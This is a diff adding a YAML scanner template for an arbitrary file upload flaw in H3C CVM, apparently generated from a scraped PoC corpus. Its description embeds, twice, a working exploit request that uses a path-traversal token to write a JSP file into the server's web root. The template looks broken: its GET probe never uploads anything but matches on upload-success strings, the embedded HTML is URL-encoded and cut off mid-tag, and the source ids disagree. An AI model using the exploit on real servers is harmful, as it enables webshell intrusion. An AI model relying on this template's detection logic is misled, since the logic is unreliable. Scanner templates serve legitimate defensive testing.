@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-5084'
+Name: 'H3CCVM前台任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cas/js/lib/buttons/stc.jsp'
+    Headers: |-
+      Content-Range: bytes 0-10/20
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】H3CCVM前台任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EH3C CVM 前台任意文件上传漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3EH3C公司依托其强大的技术实力、产品与服务优势，以及深入人心的以客户为中心的理念，为企业数据中心IaaS云计算基础架构提供最优化的虚拟化与云业务运营解决方案。通过H3C CAS CVM虚拟化管理系统实现数据中心虚拟化环境的中央管理控制，以简洁的管理界面，统一管理数据中心内所有的物理资源和虚拟资源，不仅能提高管理员的管控能力、简化日常例行工作，更可降低IT环境的复杂度和管理成本。H3C CVM存在任意文件上传漏洞，攻击者可以上传任意文件，获取webshell，控制服务器权限，读取敏感信息等。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3EH3C CVM%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E三、资产测绘%3C/h2%3E
+  %3Cul%3E
+  %3Cli%3Ehunter app.name="H3C CAS 云服务"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526869360316.png" alt="image"%3E%3C/p%3E
+  %3Ch2%3E四、漏洞复现%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /cas/fileUpload/upload?token=/../../../../../var/lib/tomcat8/webapps/cas/js/lib/buttons/stc.jsp&name=222 HTTP/1.1
+  Host: xx.xx.xx.xx
+  Content-Range: bytes 0-10/20
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Length: 23
+  <%out.print("99999");%>
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526884114795.png" alt="image"%3E%3Cbr%3E
+  文件上传位置，请求需携带请求头Content-Range: bytes 0-10/20%3C/p%3E
+  %3Cpre class="brush:bash;toolba
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6899）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106899
+  https://www.yuque.com/lemonlove7/wiki/byvlksxaw8ilmwo0
+  https://www.yuque.com/lemonlove7/wiki/byvlksxaw8ilmwo0%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718526869360316.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: H3CCVM前台任意文件上传漏洞
+    Description: |
+      【语料描述】H3CCVM前台任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EH3C CVM 前台任意文件上传漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3EH3C公司依托其强大的技术实力、产品与服务优势，以及深入人心的以客户为中心的理念，为企业数据中心IaaS云计算基础架构提供最优化的虚拟化与云业务运营解决方案。通过H3C CAS CVM虚拟化管理系统实现数据中心虚拟化环境的中央管理控制，以简洁的管理界面，统一管理数据中心内所有的物理资源和虚拟资源，不仅能提高管理员的管控能力、简化日常例行工作，更可降低IT环境的复杂度和管理成本。H3C CVM存在任意文件上传漏洞，攻击者可以上传任意文件，获取webshell，控制服务器权限，读取敏感信息等。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3EH3C CVM%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E三、资产测绘%3C/h2%3E
+      %3Cul%3E
+      %3Cli%3Ehunter app.name="H3C CAS 云服务"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526869360316.png" alt="image"%3E%3C/p%3E
+      %3Ch2%3E四、漏洞复现%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /cas/fileUpload/upload?token=/../../../../../var/lib/tomcat8/webapps/cas/js/lib/buttons/stc.jsp&name=222 HTTP/1.1
+      Host: xx.xx.xx.xx
+      Content-Range: bytes 0-10/20
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Length: 23
+      <%out.print("99999");%>
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718526884114795.png" alt="image"%3E%3Cbr%3E
+      文件上传位置，请求需携带请求头Content-Range: bytes 0-10/20%3C/p%3E
+      %3Cpre class="brush:bash;toolba
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6899）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6899)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6899). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
